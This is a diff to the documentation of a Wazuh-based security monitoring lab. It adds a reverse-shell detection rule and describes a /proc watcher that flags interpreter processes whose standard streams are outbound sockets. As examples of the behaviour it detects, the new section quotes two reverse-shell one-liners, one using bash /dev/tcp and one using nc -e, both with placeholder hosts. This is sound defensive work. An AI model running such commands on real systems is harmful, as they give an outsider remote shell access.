@@ -351,6 +351,7 @@ The lab's custom content lives in `wazuh/content/mini-soc.json`:
 | Rule | YARA – file độc hại bị phát hiện và cách ly (malicious file detected and quarantined) | `high`, MITRE T1105 |
 | Rule | YARA – webshell PHP trên web server (PHP webshell on the web server) | `critical`, MITRE T1505.003 |
 | Rule | Fail2Ban – IP bị chặn do brute force (IP banned for brute force) | `high`, MITRE T1110 |
+| Rule | Reverse shell – tiến trình kết nối ngược ra ngoài (reverse shell process) | `critical`, MITRE T1059 |
 
 Rule titles are in Vietnamese, as they appear on the dashboard. Edit the JSON file and run it again with
 `docker compose up content-init` (the script is idempotent; to reload from scratch, delete the integration in the
@@ -418,6 +419,20 @@ docker compose exec wazuh.indexer curl -sk -u "admin:$PASS" -H 'Content-Type: ap
   brute force* rule. (Wazuh 5 also has a standard *Fail2Ban banned an address* rule that reads `fail2ban.log`.)
 - Unban: `docker compose exec debian13 fail2ban-client unban --all`.
 - UFW is turned on at startup (needs `NET_ADMIN`, already granted). Turn it off with `ENABLE_UFW=false`.
+
+### 6.6 Reverse shell detection (fileless)
+
+YARA and FIM are file-based, so a reverse shell run entirely in memory (e.g. `bash -i >& /dev/tcp/host/port 0>&1`
+or `nc host port -e /bin/sh`) leaves nothing on disk and slips past them. `revshell-watch.sh` polls `/proc` every
+`REVSHELL_INTERVAL` seconds (default 10) for interpreter processes (`bash`, `sh`, `python`, `nc`, `socat`…) whose
+stdin/stdout/stderr is a **socket** with an established outbound connection — the signature of a reverse shell —
+and writes one JSON line to `/var/log/revshell/revshell.json`. The Wazuh agent reads it; the custom rule
+*Reverse shell – tiến trình kết nối ngược ra ngoài* raises a `critical` finding (MITRE T1059) with the process and
+the destination IP/port.
+
+> In Docker, Linux `auditd` can't monitor `execve` (no host audit subsystem, no `CAP_AUDIT_CONTROL`), so this
+> `/proc` watcher is the container-friendly approach. On real Ubuntu servers, use the auditd ruleset shipped with
+> production mode (`agent/ubuntu/files/auditd-mini-soc.rules.tpl`, see `docs/production.md`) for execve-level coverage.
 
 ---
 
